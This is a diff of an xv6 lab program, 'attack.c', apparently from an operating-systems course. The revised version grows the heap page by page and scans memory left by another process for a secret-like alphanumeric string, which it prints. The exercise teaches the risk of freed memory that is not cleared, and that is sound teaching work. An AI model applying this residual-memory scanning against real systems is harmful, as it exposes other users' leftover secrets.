@@ -1,68 +1,67 @@
+// attack.c
 #include "kernel/types.h"
 #include "user/user.h"
 
-#define DATASIZE (8*4096)
+#define PAGE 4096
+#define MAX_PAGES 256     
+#define MIN_SECRET_LEN 8  
+#define MAX_SECRET_LEN 64  // upper bound
 
-int main(int argc, char *argv[])
-{
-    // Allocate the same size as secret's data array
-    char *memory = sbrk(DATASIZE);
-    if(memory == (char*)-1) {
-        fprintf(2, "sbrk failed\n");
-        exit(1);
-    }
-
-    // Look for the pattern that secret.c creates
-    // secret.c does: 
-    //   strcpy(data, "This may help.");
-    //   strcpy(data + 16, argv[1]);
-    
-    // So we look for "This may help." followed by our secret
-    for(int i = 0; i < DATASIZE - 32; i++) {
-        // Check for "This may help." string
-        if(memory[i] == 'T' && memory[i+1] == 'h' && memory[i+2] == 'i' && 
-           memory[i+3] == 's' && memory[i+4] == ' ' && memory[i+5] == 'm' &&
-           memory[i+6] == 'a' && memory[i+7] == 'y' && memory[i+8] == ' ' &&
-           memory[i+9] == 'h' && memory[i+10] == 'e' && memory[i+11] == 'l' &&
-           memory[i+12] == 'p' && memory[i+13] == '.') {
-            
-            // Found the marker! The secret should be at offset +16 from here
-            char *secret_start = &memory[i + 16];
-            
-            // Print the secret (it's null-terminated)
-            for(int j = 0; j < DATASIZE - (i + 16); j++) {
-                if(secret_start[j] == 0) break;
-                write(1, &secret_start[j], 1);
-            }
-            write(1, "\n", 1);
-            exit(0);
-        }
-    }
-
-    // If not found with first strategy, try allocating more memory
-    // Sometimes the freed pages might be in a different location
-    for(int attempt = 0; attempt < 3; attempt++) {
-        char *more_mem = sbrk(4096);
-        if(more_mem == (char*)-1) break;
-        
-        for(int i = 0; i < 4096 - 32; i++) {
-            if(more_mem[i] == 'T' && more_mem[i+1] == 'h' && more_mem[i+2] == 'i' && 
-               more_mem[i+3] == 's' && more_mem[i+4] == ' ' && more_mem[i+5] == 'm' &&
-               more_mem[i+6] == 'a' && more_mem[i+7] == 'y' && more_mem[i+8] == ' ' &&
-               more_mem[i+9] == 'h' && more_mem[i+10] == 'e' && more_mem[i+11] == 'l' &&
-               more_mem[i+12] == 'p' && more_mem[i+13] == '.') {
-                
-                char *secret_start = &more_mem[i + 16];
-                for(int j = 0; j < 4096 - (i + 16); j++) {
-                    if(secret_start[j] == 0) break;
-                    write(1, &secret_start[j], 1);
-                }
-                write(1, "\n", 1);
-                exit(0);
-            }
-        }
-    }
-
-    fprintf(2, "Secret not found\n");
-    exit(1);
+static int is_alnum(char c) {
+  if (c >= '0' && c <= '9') return 1;
+  if (c >= 'A' && c <= 'Z') return 1;
+  if (c >= 'a' && c <= 'z') return 1;
+  return 0;
 }
+
+static int looks_like_secret(char *p, int start, int end) {
+  int len = end - start;
+  if (len < MIN_SECRET_LEN || len > MAX_SECRET_LEN) return 0;
+
+  int has_lower = 0, has_upper = 0, has_digit = 0;
+  for (int i = start; i < end; i++) {
+    char c = p[i];
+    if (c >= 'a' && c <= 'z') has_lower = 1;
+    else if (c >= 'A' && c <= 'Z') has_upper = 1;
+    else if (c >= '0' && c <= '9') has_digit = 1;
+    else return 0; // non-alnum found
+  }
+
+  if (has_lower && has_upper && has_digit) return 1;
+  return 0;
+}
+
+static int scan_page(char *p, int size) {
+  for (int i = 0; i < size; i++) {
+    if (!is_alnum(p[i])) continue;
+    int j = i;
+    while (j < size && is_alnum(p[j]) && (j - i) <= MAX_SECRET_LEN) j++;
+
+
+    if (j < size && p[j] == '\0') {
+      if (looks_like_secret(p, i, j)) {
+        int len = j - i;
+        write(1, p + i, len);
+        write(1, "\n", 1);
+        return 1;
+      }
+    }
+    i = j;
+  }
+  return 0;
+}
+
+int main(int argc, char *argv[]) {
+  for (int pg = 0; pg < MAX_PAGES; pg++) {
+    char *mem = sbrk(PAGE);
+    if (mem == (char *) -1) {
+      fprintf(2, "sbrk failed\n");
+      exit(1);
+    }
+    if (scan_page(mem, PAGE)) exit(0);
+  }
+
+  fprintf(2, "Secret not found\n");
+  exit(1);
+}
+
